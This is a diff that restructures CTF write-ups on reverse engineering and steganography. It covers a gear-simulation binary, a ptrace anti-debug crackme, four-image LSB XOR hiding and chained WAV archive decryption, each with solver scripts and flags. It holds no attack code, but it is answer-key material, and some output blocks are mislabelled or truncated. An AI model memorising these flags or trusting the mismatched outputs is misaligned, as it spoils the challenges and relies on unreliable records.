-1. Entry point and `main` (`0x1002d90` / `0x1002dd0`): - The starting orientations `rot[5][6]` are copied from `.rodata` (`0x1000330`–`0x100039f`) into `.bss` (`0x10085b0`–`0x100861f`), with `0x1008620` zeroed. - The board row pointer table at `0x10003b0` maps row indices `0..4` to: - Row 0 (`0x1000459`): `XLBBXX` - Row 1 (`0x1000460`): `XBLLBX` - Row 2 (`0x100047d`): `XLXXF.` - Row 3 (`0x100046b`): `FXBBFL` - Row 4 (`0x1000476`): `XFFX.B` - After printing the starting tray and prompt, `main` runs a loop (unrolled) of 7 turns.
+**Core Mechanism:** 1. **Entry point and `main` (`0x1002d90` / `0x1002dd0`)**: - The starting orientations `rot[5][6]` are copied from `.rodata` (`0x1000330`–`0x100039f`) into `.bss` (`0x10085b0`–`0x100861f`), with `0x1008620` zeroed. - The board row pointer table at `0x10003b0` maps row indices `0..4` to: - Row 0 (`0x1000459`): `XLBBXX` - Row 1 (`0x1000460`): `XBLLBX` - Row 2 (`0x100047d`): `XLXXF.` - Row 3 (`0x100046b`): `FXBBFL` - Row 4 (`0x1000476`): `XFFX.B` - After printing the starting tray and prompt, `main` runs a loop (unrolled) of **7 turns**.
 
-## Step-by-Step Execution
-1. Challenge Overview: The provided binary simulates a 5×6 grid of rotating mechanical gears (`B`, `L`, `F`, `X`, and empty `.` cells).
-2. Initial Observations: Running `file` on the attached binary identified it as a small, statically linked, stripped 64-bit x86-64 ELF executable (26,712 bytes).
-3. Technical Analysis: 1. Entry point and `main` (`0x1002d90` / `0x1002dd0`): - The starting orientations `rot[5][6]` are copied from `.rodata` (`0x1000330`–`0x100039f`) into `.bss` (`0x10085b0`–`0x100861f`), with `0x1008620` zeroed.
-4. Solution Walkthrough: 1. Inspect binary format and initial behavior: Checked file metadata with `ls`/`file` and ran the binary to capture the starting orientation tray and task description.
-5. Result: After 7 turns, the computed resting tray was: Passing this tray to `./the-machine` produced: Flag: `BYPASS_CTF{the_machine_that_never_ran_remembers_who_moved_first}`
+## Chronological Investigation & Execution
+### Step 1: 1. The Machine That Never Ran
+**Points:** 250 **Author:** devjr
 
-## Scripts & Terminal Output Proof
-### `solve_machine.py`
+*Script (`solve_machine.py`):*
 ```python
 import subprocess
 
@@ -12703,7 +12804,12 @@ print("\nBinary output:")
 print(proc.stdout.decode())
 ```
 
-### Terminal Output 1
+- Screenshot: Binary And Starting Tray (`./evidence/the-machine-that-never-ran/01-binary-and-starting-tray.png`)
+
+### Step 2: Challenge Overview
+The provided binary simulates a 5×6 grid of rotating mechanical gears (`B`, `L`, `F`, `X`, and empty `.` cells). On each turn, a plunger strikes cell `(2, 0)` on its left face (`d = 3`), propagating pulses through connected gear ports and rotating each...
+
+*Output (Terminal Output 1):*
 ```text
 THE MACHINE THAT NEVER RAN
 
@@ -12722,7 +12828,12 @@ Enter the resting tray: 5 lines of 6 characters (keep '.' for empty cells).
 incorrect
 ```
 
-### Terminal Output 2
+- Screenshot: Embedded Gear Layout (`./evidence/the-machine-that-never-ran/02-embedded-gear-layout.png`)
+
+### Step 3: Initial Observations
+Running `file` on the attached binary identified it as a small, statically linked, stripped 64-bit x86-64 ELF executable (26,712 bytes).
+
+*Output (Terminal Output 2):*
 ```text
 100331
 301132
@@ -12731,10 +12842,35 @@ incorrect
 3010.0
 ```
 
-## Evidence & Screenshots
-- Binary And Starting Tray (`./evidence/the-machine-that-never-ran/01-binary-and-starting-tray.png`)
-- Embedded Gear Layout (`./evidence/the-machine-that-never-ran/02-embedded-gear-layout.png`)
-- Simulation And Final Flag (`./evidence/the-machine-that-never-ran/03-simulation-and-final-flag.png`)
+- Screenshot: Simulation And Final Flag (`./evidence/the-machine-that-never-ran/03-simulation-and-final-flag.png`)
+
+### Step 4: Technical Analysis
+1. **Entry point and `main` (`0x1002d90` / `0x1002dd0`)**: - The starting orientations `rot[5][6]` are copied from `.rodata` (`0x1000330`–`0x100039f`) into `.bss` (`0x10085b0`–`0x100861f`), with `0x1008620` zeroed.
+
+*Output (Terminal Output 3):*
+```text
+THE MACHINE THAT NEVER RAN
+
+The tray was set up and never wound. Starting positions:
+
+000231
+223222
+12032.
+223123
+3033.0
+
+The plunger strikes cell (2,0) on its marked face, once per turn.
+Wind the spring 7 turns and let it run down.
+Enter the resting tray: 5 lines of 6 characters (keep '.' for empty cells).
+
+BYPASS_CTF{the_machine_that_never_ran_remembers_who_moved_first}
+```
+
+### Step 5: Solution Walkthrough
+1. **Inspect binary format and initial behavior**: Checked file metadata with `ls`/`file` and ran the binary to capture the starting orientation tray and task description.
+
+### Step 6: Result
+After 7 turns, the computed resting tray was: Passing this tray to `./the-machine` produced: **Flag:** `BYPASS_CTF{the_machine_that_never_ran_remembers_who_moved_first}`
 
 ## Verified Flag
 ```text
@@ -12742,7 +12878,7 @@ BYPASS_CTF{the_machine_that_never_ran_remembers_who_moved_first}
 ```
 
 ## Takeaway
-Deterministic verification across all Reverse Engineering layers recovered The Machine That Never Ran.
+Deterministic verification across all Reverse Engineering stages recovered The Machine That Never Ran.
 
 ---
 
@@ -12755,21 +12891,27 @@ Deterministic verification across all Reverse Engineering layers recovered The M
 - **Techniques:** ELF / Binary RE
 
 ## Challenge Description
-> 
+> Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): boot Anti-Debug, Opaque Predicate & Algebraic Inversion. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): boot Anti-Debug, Opaque Predicate & Algebraic Inversion. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): boot Anti-Debug, Opaque Predicate & Algebraic Inversion. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
+**Core Mechanism:** Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): boot Anti-Debug, Opaque Predicate & Algebraic Inversion. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Step-by-Step Execution
-1. Tweaked: Approach-First ELF64 Reverse Engineering: .init_array ptrace Anti-Debug Unpacking, Opaque Predicate Decoy Elimination & Bijective S-Box Algebraic Inversion
-2. Executive Summary: Tweaked is a 16,736-byte unstripped ELF64 x86-64 PIE binary (from challenge.c) that conceals its real flag validator behind three classic reverse-engineering layers: (1) an .init_array constructor (boot @ 0x1140) that...
-3. Binary & Section Map: An approach-first static triage of the unstripped ELF64 PIE image maps every constructor, validator, .rodata ciphertext table, and .bss runtime state variable before touching dynamic execution:
-4. Step-by-Step Reversing & Algebraic Inversion: 3.1 Anti-Debug & Constructor Unpacking (boot @ 0x1140) Registered in .init_array at 0x3d78, boot (0x1140) executes before main.
+## Chronological Investigation & Execution
+### Step 1: Tweaked
+Approach-First ELF64 Reverse Engineering: .init_array ptrace Anti-Debug Unpacking, Opaque Predicate Decoy Elimination & Bijective S-Box Algebraic Inversion
+
+### Step 2: Executive Summary
+Tweaked is a 16,736-byte unstripped ELF64 x86-64 PIE binary (from challenge.c) that conceals its real flag validator behind three classic reverse-engineering layers: (1) an .init_array constructor (boot @ 0x1140) that uses ptrace(PTRACE_TRACEME) and a conditional move (cmove) to...
+
+### Step 3: Binary & Section Map
+An approach-first static triage of the unstripped ELF64 PIE image maps every constructor, validator, .rodata ciphertext table, and .bss runtime state variable before touching dynamic execution:
+
+### Step 4: Step-by-Step Reversing & Algebraic Inversion
+3.1 Anti-Debug & Constructor Unpacking (boot @ 0x1140) Registered in .init_array at 0x3d78, boot (0x1140) executes before main. It invokes ptrace(PTRACE_TRACEME, 0, 0, 0) and uses a branchless cmove instruction to select the unpacking key: 0x3c when untraced (ptrace returns 0),...
 
 ## Verified Flag
 ```text
@@ -12796,23 +12938,121 @@ Pre-main Constructors & Silent Anti-Debug: Always inspect .init_array constructo
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/Breath%20We%20Lost)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 This challenge combines multi-image LSB (least significant bit) steganography with a substitution cipher. Four seemingly ordinary radiograph PNG images hide a shared binary image across their combined LSB planes when combined via bitwise XOR. That hidden image provides a case-sensitive, 3-letter-token-to-character lexicon used to decode the given transmission into the flag.
 
-- Extracting `The_Breath_We_Lost.zip` produced four PNG files (`Patient_01.png`–`Patient_04.png`) and `SHA256SUMS.txt`. - All four images share identical dimensions and format: `1024 × 1024`, `RGB`, `uint8`, with identical PNG metadata (`srgb: 0`, `gamma: 0.45455`, `dpi: (95.9866, 95.9866)`). - Pixel value ranges: - `Patient_01.png`: min `8`, max `189` - `Patient_02.png`: min `6`, max `193` - `Patient_03.png`: min `7`, max `191` - `Patient_04.png`: min `6`, max `195` - Checking channel differences confirmed every image is grayscale-encoded in RGB (`R == G == B` for all pixels across all four images).
+- Extracting `The_Breath_We_Lost.zip` produced four PNG files (`Patient_01.png`–`Patient_04.png`) and `SHA256SUMS.txt`. - All four images share identical dimensions and format: `1024 × 1024`, `RGB`, `uint8`, with identical PNG metadata (`srgb: 0`, `gamma: 0.45455`, `dpi: (95.9866, 95.9866)`). - Pixel value ranges: - `Patient_01.png`: min `8`, max `189` - `Patient_02.png`: min `6`, max `193` - `Patient_03.png`: min `7`, max `191` - `Patient_04.png`: min `6`, max `195` - Checking channel differences confirmed every image is grayscale-encoded in RGB (`R == G == B` for all pixels across all four...
 
-## Core Mechanism / Vulnerability / Math
-The challenge note directly points to the hiding mechanism: - "The vocabulary is not on any single plate." → The data is distributed across all four images. - "Ignore what the eye can see. Even the smallest traces can cancel one another out." → Bitwise XOR (`^`) on the least significant bit (bit 0) plane cancels out the random/masking LSB data, leaving the hidden binary image intact. When computing `arrs[0] ^ arrs[1] ^ arrs[2] ^ arrs[3]`: - Bit planes `1` through `4` show means close to `0.500` (statistically consistent with noise).
+**Core Mechanism:** The challenge note directly points to the hiding mechanism: - *"The vocabulary is not on any single plate."* → The data is distributed across all four images. - *"Ignore what the eye can see. Even the smallest traces can cancel one another out."* → Bitwise XOR (`^`) on the least significant bit (bit 0) plane cancels out the random/masking LSB data, leaving the hidden binary image intact. When computing `arrs[0] ^ arrs[1] ^ arrs[2] ^ arrs[3]`: - Bit planes `1` through `4` show means close to `0.500` (statistically consistent with noise).
 
-## Step-by-Step Execution
-1. Inspect and extract the archive: The zip contents were listed and extracted into `extracted/` to examine the four radiograph files. Key output:
-2. Inspect PNG metadata, dimensions, and value ranges: All four images were loaded with Pillow and converted to NumPy arrays to confirm identical resolution and alignment before pixel-wise operations. Output:
-3. Check channel equality and XOR all four images across bit planes: To test whether data was hidden per channel or across bit planes, channel differences and the statistical distribution of each bit plane in the 4-way XOR were computed, and the bit-0 plane was exported as images. Output:
-4. Read the recovered lexicon image: Inspecting `xor_lsb_r.png` revealed the Quarantine Field Lexicon image (`CASE 04 | TOKEN = SYMBOL | CASE SENSITIVE`) containing the complete token-to-character mapping and the instruction: "READ LEFT TO RIGHT. ONE TOKEN, ONE CHARACTER.
-5. Decode the transmission: Each of the 30 space-separated tokens from the prompt was mapped using the recovered lexicon via Python to avoid manual transcription errors. Output:
+## Chronological Investigation & Execution
+### Step 1: Inspect and extract the archive
+The zip contents were listed and extracted into `extracted/` to examine the four radiograph files. Key output:
 
-## Scripts & Terminal Output Proof
-### `decode.py`
+```bash
+unzip -l media_1798307069380_6f485163.zip && mkdir -p extracted && unzip -o media_1798307069380_6f485163.zip -d extracted && ls -la extracted
+```
+
+*Output (Step Output):*
+```text
+Archive:  media_1798307069380_6f485163.zip
+     Length      Date    Time    Name
+   ---------  ---------- -----   ----
+      800561  2026-12-24 19:13   Patient_01.png
+      794010  2026-12-24 19:13   Patient_02.png
+      802230  2026-12-24 19:13   Patient_03.png
+      799505  2026-12-24 19:13   Patient_04.png
+         405  2026-12-24 19:13   SHA256SUMS.txt
+   ---------                     -------
+     3196711                     5 files
+```
+
+- Screenshot: Archive And Integrity (`./evidence/breath-we-lost/01-archive-and-integrity.png`)
+
+### Step 2: Inspect PNG metadata, dimensions, and value ranges
+All four images were loaded with Pillow and converted to NumPy arrays to confirm identical resolution and alignment before pixel-wise operations. Output:
+
+```bash
+python3 -c "
+   from PIL import Image
+   import numpy as np
+
+   imgs = [Image.open(f'extracted/Patient_0{i}.png') for i in range(1, 5)]
+   for i, im in enumerate(imgs, 1):
+       print(f'Patient_0{i}: mode={im.mode}, size={im.size}, info={im.info}')
+
+   arrs = [np.array(im) for im in imgs]
+   for i, a in enumerate(arrs, 1):
+       print(f'Patient_0{i} shape={a.shape}, dtype={a.dtype}, min={a.min()}, max={a.max()}')
+   "
+```
+
+*Output (Step Output):*
+```text
+Patient_01: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
+   Patient_02: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
+   Patient_03: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
+   Patient_04: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
+   Patient_01 shape=(1024, 1024, 3), dtype=uint8, min=8, max=189
+   Patient_02 shape=(1024, 1024, 3), dtype=uint8, min=6, max=193
+   Patient_03 shape=(1024, 1024, 3), dtype=uint8, min=7, max=191
+   Patient_04 shape=(1024, 1024, 3), dtype=uint8, min=6, max=195
+```
+
+- Screenshot: Xor Bit Plane Analysis (`./evidence/breath-we-lost/02-xor-bit-plane-analysis.png`)
+
+### Step 3: Check channel equality and XOR all four images across bit planes
+To test whether data was hidden per channel or across bit planes, channel differences and the statistical distribution of each bit plane in the 4-way XOR were computed, and the bit-0 plane was exported as images. Output:
+
+```bash
+python3 -c "
+   from PIL import Image
+   import numpy as np
+
+   arrs = [np.array(Image.open(f'extracted/Patient_0{i}.png')) for i in range(1, 5)]
+   for i, a in enumerate(arrs, 1):
+       rg = np.sum(a[:,:,0] != a[:,:,1])
+       rb = np.sum(a[:,:,0] != a[:,:,2])
+       gb = np.sum(a[:,:,1] != a[:,:,2])
+       print(f'Patient_0{i}: R!=G: {rg}, R!=B: {rb}, G!=B: {gb}')
+
+   xor_all = arrs[0] ^ arrs[1] ^ arrs[2] ^ arrs[3]
+   for bit in range(8):
+       plane = (xor_all >> bit) & 1
+       print(f'XOR bit {bit}: mean={plane.mean():.6f}, unique_per_channel={[np.unique(plane[:,:,c], return_counts=True)[1].tolist() for c in range(3)]}')
+
+   # Save XOR bit 0 image to view
+   Image.fromarray(((xor_all & 1) * 255).astype(np.uint8)).save('xor_lsb.png')
+   Image.fromarray((((xor_all[:,:,0] & 1) * 255)).astype(np.uint8)).save('xor_lsb_r.png')
+   Image.fromarray((((xor_all[:,:,1] & 1) * 255)).astype(np.uint8)).save('xor_lsb_g.png')
+   Image.fromarray((((xor_all[:,:,2] & 1) * 255)).astype(np.uint8)).save('xor_lsb_b.png')
+   print('Saved xor_lsb images')
+   "
+```
+
+*Output (Step Output):*
+```text
+Patient_01: R!=G: 0, R!=B: 0, G!=B: 0
+   Patient_02: R!=G: 0, R!=B: 0, G!=B: 0
+   Patient_03: R!=G: 0, R!=B: 0, G!=B: 0
+   Patient_04: R!=G: 0, R!=B: 0, G!=B: 0
+   XOR bit 0: mean=0.034822, unique_per_channel=[[1012063, 36513], [1012063, 36513], [1012063, 36513]]
+   XOR bit 1: mean=0.500202, unique_per_channel=[[524076, 524500], [524076, 524500], [524076, 524500]]
+   XOR bit 2: mean=0.500975, unique_per_channel=[[523266, 525310], [523266, 525310], [523266, 525310]]
+   XOR bit 3: mean=0.498723, unique_per_channel=[[525627, 522949], [525627, 522949], [525627, 522949]]
+   XOR bit 4: mean=0.501333, unique_per_channel=[[522890, 525686], [522890, 525686], [522890, 525686]]
+   XOR bit 5: mean=0.480874, unique_per_channel=[[544343, 504233], [544343, 504233], [544343, 504233]]
+   XOR bit 6: mean=0.371066, unique_per_channel=[[659485, 389091], [659485, 389091], [659485, 389091]]
+   XOR bit 7: mean=0.194749, unique_per_channel=[[844367, 204209], [844367, 204209], [844367, 204209]]
+   Saved xor_lsb images
+```
+
+- Screenshot: Recovered Quarantine Lexicon (`./evidence/breath-we-lost/03-recovered-quarantine-lexicon.png`)
+
+### Step 4: Read the recovered lexicon image
+Inspecting `xor_lsb_r.png` revealed the **Quarantine Field Lexicon** image (`CASE 04 | TOKEN = SYMBOL | CASE SENSITIVE`) containing the complete token-to-character mapping and the instruction: *"READ LEFT TO RIGHT. ONE TOKEN, ONE CHARACTER.
+
+*Script (`decode.py`):*
 ```python
 lexicon = {
     'ash':'a', 'bog':'b', 'cap':'c', 'dew':'d',
@@ -12842,36 +13082,7 @@ print("\n=== RECOVERED FLAG ===")
 print("".join(lexicon[t] for t in tokens))
 ```
 
-### `extract_lsb.py`
-```python
-from PIL import Image
-import numpy as np
-
-arrs = []
-
-print("=== RADIOGRAPH ANALYSIS ===")
-for i in range(1, 5):
-    a = np.array(Image.open(f"extracted/Patient_0{i}.png"))
-    arrs.append(a)
-    gray = np.array_equal(a[:,:,0], a[:,:,1]) and np.array_equal(a[:,:,0], a[:,:,2])
-    print(f"Patient_0{i}: {a.shape}, grayscale={gray}")
-
-xor_all = arrs[0] ^ arrs[1] ^ arrs[2] ^ arrs[3]
-
-print("\n=== FOUR-WAY XOR BIT PLANES ===")
-for bit in range(8):
-    plane = (xor_all >> bit) & 1
-    print(f"Bit {bit}: mean={plane.mean():.6f}")
-
-lsb = xor_all[:,:,0] & 1
-Image.fromarray((lsb * 255).astype(np.uint8)).save("replay/xor_lsb_r.png")
-
-print("\nLSB white pixels:", int(lsb.sum()))
-print("LSB black pixels:", int(lsb.size - lsb.sum()))
-print("Recovered image: replay/xor_lsb_r.png")
-```
-
-### Terminal Output 1
+*Output (Terminal Output 1):*
 ```text
 Archive:  media_1798307069380_6f485163.zip
      Length      Date    Time    Name
@@ -12885,23 +13096,66 @@ Archive:  media_1798307069380_6f485163.zip
      3196711                     5 files
 ```
 
-### Terminal Output 2
-```text
-Patient_01: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
-   Patient_02: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
-   Patient_03: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
-   Patient_04: mode=RGB, size=(1024, 1024), info={'srgb': 0, 'gamma': 0.45455, 'dpi': (95.9866, 95.9866)}
-   Patient_01 shape=(1024, 1024, 3), dtype=uint8, min=8, max=189
-   Patient_02 shape=(1024, 1024, 3), dtype=uint8, min=6, max=193
-   Patient_03 shape=(1024, 1024, 3), dtype=uint8, min=7, max=191
-   Patient_04 shape=(1024, 1024, 3), dtype=uint8, min=6, max=195
+- Screenshot: Transmission Decoding And Flag (`./evidence/breath-we-lost/04-transmission-decoding-and-flag.png`)
+
+### Step 5: Decode the transmission
+Each of the 30 space-separated tokens from the prompt was mapped using the recovered lexicon via Python to avoid manual transcription errors. Output:
+
+```bash
+python3 -c "
+   lexicon = {
+       'ash': 'a', 'bog': 'b', 'cap': 'c', 'dew': 'd', 'elm': 'e',
+       'fog': 'f', 'gap': 'g', 'hex': 'h', 'ivy': 'i', 'jar': 'j',
+       'kit': 'k', 'log': 'l', 'mud': 'm',
+       'net': 'n', 'oak': 'o', 'pod': 'p', 'qat': 'q', 'rag': 'r',
+       'sap': 's', 'tar': 't', 'urn': 'u', 'vet': 'v', 'web': 'w',
+       'axe': 'x', 'yam': 'y', 'zip': 'z',
+       'ape': 'A', 'bat': 'B', 'cup': 'C', 'fin': 'F', 'pin': 'P',
+       'sun': 'S', 'tin': 'T', 'yak': 'Y',
+       'rut': '_', 'den': '{', 'lid': '}',
+   }
+
+   msg = 'bat yak pin ape sun sun rut cup tin fin den elm net dew urn rag elm rut ash net dew rut sap urn rag vet ivy vet elm lid'
+   tokens = msg.split()
+   decoded = ''.join(lexicon[t] for t in tokens)
+   print(f'Token count: {len(tokens)}')
+   for i, t in enumerate(tokens):
+       print(f'{i+1:2d}: {t} -> {lexicon[t]}')
+   print('\nFlag:', decoded)
+   "
 ```
 
-## Evidence & Screenshots
-- Archive And Integrity (`./evidence/breath-we-lost/01-archive-and-integrity.png`)
-- Xor Bit Plane Analysis (`./evidence/breath-we-lost/02-xor-bit-plane-analysis.png`)
-- Recovered Quarantine Lexicon (`./evidence/breath-we-lost/03-recovered-quarantine-lexicon.png`)
-- Transmission Decoding And Flag (`./evidence/breath-we-lost/04-transmission-decoding-and-flag.png`)
+*Output (Step Output):*
+```text
+Token count: 30
+    1: bat -> B
+    2: yak -> Y
+    3: pin -> P
+    4: ape -> A
+    5: sun -> S
+    6: sun -> S
+    7: rut -> _
+    8: cup -> C
+    9: tin -> T
+   10: fin -> F
+   11: den -> {
+   12: elm -> e
+   13: net -> n
+   14: dew -> d
+   15: urn -> u
+   16: rag -> r
+   17: elm -> e
+   18: rut -> _
+   19: ash -> a
+   20: net -> n
+   21: dew -> d
+   22: rut -> _
+   23: sap -> s
+   24: urn -> u
+   25: rag -> r
+   26: vet -> v
+   27: ivy -> i
+```
 
 ## Verified Flag
 ```text
@@ -12909,7 +13163,7 @@ BYPASS_CTF{endure_and_survive}
 ```
 
 ## Takeaway
-Deterministic verification across all Steganography layers recovered Breath We Lost.
+Deterministic verification across all Steganography stages recovered Breath We Lost.
 
 ---
 
@@ -12926,24 +13180,17 @@ Deterministic verification across all Steganography layers recovered Breath We L
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/Dead%20Air%20Hymn)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 `Dead_Air_Hymn.wav` is a multi-layer steganographic and cryptographic container. It embeds: 1. An initial dispatch seed encoded as differential stereo DTMF packets protected by column-interleaved Hamming(7,4) FEC, framing sync markers (`DABCA1`), and CRC verification (documented via `nrly` chunk; recovered prior to this session as `DISPATCH-E02E116A84FBD5D1175F53FBC32DDDEB1A55AD55EF66B762`). 2. A 55-record encrypted archive stored in the low nibbles of little-endian 16-bit samples inside a custom RIFF chunk (`nARC`), indexed by JSON metadata in the `nIDX` chunk.
 
-Parsing the RIFF/WAVE header of `Dead_Air_Hymn.wav` revealed five chunks: `nrly` chunk JSON: `nIDX` chunk JSON:
+Parsing the RIFF/WAVE header of `Dead_Air_Hymn.wav` revealed five chunks: **`nrly` chunk JSON:** **`nIDX` chunk JSON:**
 
-## Core Mechanism / Vulnerability / Math
-1. `nARC` Extraction: Reading the 4,704,852-byte `nARC` payload as little-endian unsigned 16-bit integers (`<u2`) and masking the low nibble (`& 0xF`) yields 2,352,426 nibbles. Packing consecutive nibble pairs (high nibble first) reconstructs a `1,176,213`-byte stream consisting of 55 length-prefixed (`u32le`) ciphertexts with zero leftover bytes. 2. Chained Key Derivation: For 1-based record number `seq`, the decryption keystream is: XORing `ciphertext` with `keystream` yields a `zlib` stream (header `78da` on all verified records).
+**Core Mechanism:** 1. **`nARC` Extraction:** Reading the 4,704,852-byte `nARC` payload as little-endian unsigned 16-bit integers (`<u2`) and masking the low nibble (`& 0xF`) yields 2,352,426 nibbles. Packing consecutive nibble pairs (high nibble first) reconstructs a `1,176,213`-byte stream consisting of 55 length-prefixed (`u32le`) ciphertexts with **zero leftover bytes**. 2. **Chained Key Derivation:** For 1-based record number `seq`, the decryption keystream is: XORing `ciphertext` with `keystream` yields a `zlib` stream (header `78da` on all verified records).
 
-## Step-by-Step Execution
-1. Inspect RIFF chunks and verify environment: Parsed `fmt `, `nrly`, `data`, `nIDX`, and `nARC` chunks from `Dead_Air_Hymn.wav`. Verified `numpy`, `scipy`, and `sympy` availability.
-2. Extract all 55 ciphertexts and confirm exact framing: Implemented `extract_records()` and `decrypt_record()` in `arc.py` and verified exact consumption of all `1,176,213` reconstructed bytes (`0` leftover bytes).
-3. Independently reproduce Records 1–18 from the dispatch seed: Using `DISPATCH-E02E116A84FBD5D1175F53FBC32DDDEB1A55AD55EF66B762` (recovered in the prior session from the differential DTMF stream), solved Records 1–18 sequentially via `solve_01.py`–`solve_18.py`, confirming each matched handoff checkpoints (e.g., Record 3...
-4. Solve Record 19 and resolve the Record 20 decryption failure: - Instrumented Records 18, 19, and 20 key derivation to confirm `decrypt_record()` matched `nIDX` literally (`b"DH" || u32be(seq) || prev_utf8`).
-5. Solve Records 20–54 sequentially: Wrote dedicated solvers `solve_20.py` through `solve_54.py` reusing shared finite-field helpers in `gf.py` (Gaussian elimination, polynomial division, Berlekamp–Welch decoding, interpolation).
-6. Decrypt Record 55 (Terminal Flag): Solving Record 54 (`Perspective Survey`: `7,3`; `Sequence Alignment`: optimal cost `165`, 102 operations) produced the keystream for Record 55 (66 bytes), which decrypted and inflated directly to the UTF-8 flag.
+## Chronological Investigation & Execution
+### Step 1: Inspect RIFF chunks and verify environment
+Parsed `fmt `, `nrly`, `data`, `nIDX`, and `nARC` chunks from `Dead_Air_Hymn.wav`. Verified `numpy`, `scipy`, and `sympy` availability.
 
-## Scripts & Terminal Output Proof
-### Command
 ```python
 import struct, zlib, hashlib, json, os, numpy as np
 
@@ -12989,13 +13236,19 @@ def decrypt_record(recs, seq, prev_str):
     return pt.decode("utf-8")
 ```
 
-### Terminal Output 1
+### Step 2: Extract all 55 ciphertexts and confirm exact framing
+Implemented `extract_records()` and `decrypt_record()` in `arc.py` and verified exact consumption of all `1,176,213` reconstructed bytes (`0` leftover bytes).
+
+*Output (Terminal Output 1):*
 ```text
 seed = b"DH" + struct.pack(">I", seq) + prev_str.encode("utf-8")
    keystream = SHAKE256(seed).digest(len(ciphertext))
 ```
 
-### Terminal Output 2
+### Step 3: Independently reproduce Records 1–18 from the dispatch seed
+Using `DISPATCH-E02E116A84FBD5D1175F53FBC32DDDEB1A55AD55EF66B762` (recovered in the prior session from the differential DTMF stream), solved Records 1–18 sequentially via `solve_01.py`–`solve_18.py`, confirming each matched handoff checkpoints (e.g., Record 3 initial cell `60789`, Record 6 prime `65543`, Record 7 QAP optimum `7272`,...
+
+*Output (Terminal Output 2):*
 ```text
 Item 0: 7,3
 Item 1 cost: 165 ops len: 102
@@ -13006,13 +13259,22 @@ FINAL FLAG (RECORD 55):
 ===========================================
 ```
 
+### Step 4: Solve Record 19 and resolve the Record 20 decryption failure
+- Instrumented Records 18, 19, and 20 key derivation to confirm `decrypt_record()` matched `nIDX` literally (`b"DH" || u32be(seq) || prev_utf8`). - Audited all 35 stations in `Relative Datum` against the recovered global frame transforms: - `true (17): S00,S05,S06,S07,S08,S13,S15,S20,S21,S22,S23,S24,S25,S28,S30,S33,S34` - `false (15):...
+
+### Step 5: Solve Records 20–54 sequentially
+Wrote dedicated solvers `solve_20.py` through `solve_54.py` reusing shared finite-field helpers in `gf.py` (Gaussian elimination, polynomial division, Berlekamp–Welch decoding, interpolation).
+
+### Step 6: Decrypt Record 55 (Terminal Flag)
+Solving Record 54 (`Perspective Survey`: `7,3`; `Sequence Alignment`: optimal cost `165`, 102 operations) produced the keystream for Record 55 (66 bytes), which decrypted and inflated directly to the UTF-8 flag.
+
 ## Verified Flag
 ```text
 BYPASS_CTF{dead_air_hymn_1d946854842a069aa56e4dec90da72fb}
 ```
 
 ## Takeaway
-Deterministic verification across all Steganography layers recovered Dead Air Hymn.
+Deterministic verification across all Steganography stages recovered Dead Air Hymn.
 
 ---
 
@@ -13029,24 +13291,18 @@ Deterministic verification across all Steganography layers recovered Dead Air Hy
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Steganography/Nocture%20Relay)
 
-## Challenge Overview & Triage
-`Nocturne_Relay.wav` is a stereo 8000 Hz PCM WAV container embedding two custom metadata chunks (`nrly`, `nIDX`) and a 6.86 MB payload chunk (`nARC`). Solving the challenge requires two stages: 1. Stage 1 (`NR2` DTMF Relay): Decode a clock-stretched, differential-stereo DTMF transmission inside the `data` chunk using a 16-tone pilot, alternating symbol durations, and column-major Hamming(7,4) FEC to recover a `DISPATCH-...` seed token. 2. Stage 2 (`NRC4` Chained Archive): Extract 61 encrypted records from the low nibbles of little-endian `u16` samples in the `nARC` chunk.
+## Triage & Core Vulnerability Summary
+`Nocturne_Relay.wav` is a stereo 8000 Hz PCM WAV container embedding two custom metadata chunks (`nrly`, `nIDX`) and a 6.86 MB payload chunk (`nARC`). Solving the challenge requires two stages: 1. **Stage 1 (`NR2` DTMF Relay):** Decode a clock-stretched, differential-stereo DTMF transmission inside the `data` chunk using a 16-tone pilot, alternating symbol durations, and column-major Hamming(7,4) FEC to recover a `DISPATCH-...` seed token. 2. **Stage 2 (`NRC4` Chained Archive):** Extract 61 encrypted records from the low nibbles of little-endian `u16` samples in the `nARC` chunk.
 
 1. Audio format inspection via `file` and `wave`: 2. Channel comparison showed Left and Right are not identical (`L==R? False`, `max|L-R|: 9274`). 3. Parsing the RIFF container revealed three non-standard chunks alongside `fmt ` and `data`: 4. Dumping `nrly` and `nIDX` gave the exact specifications for both stages:
 
-## Core Mechanism / Vulnerability / Math
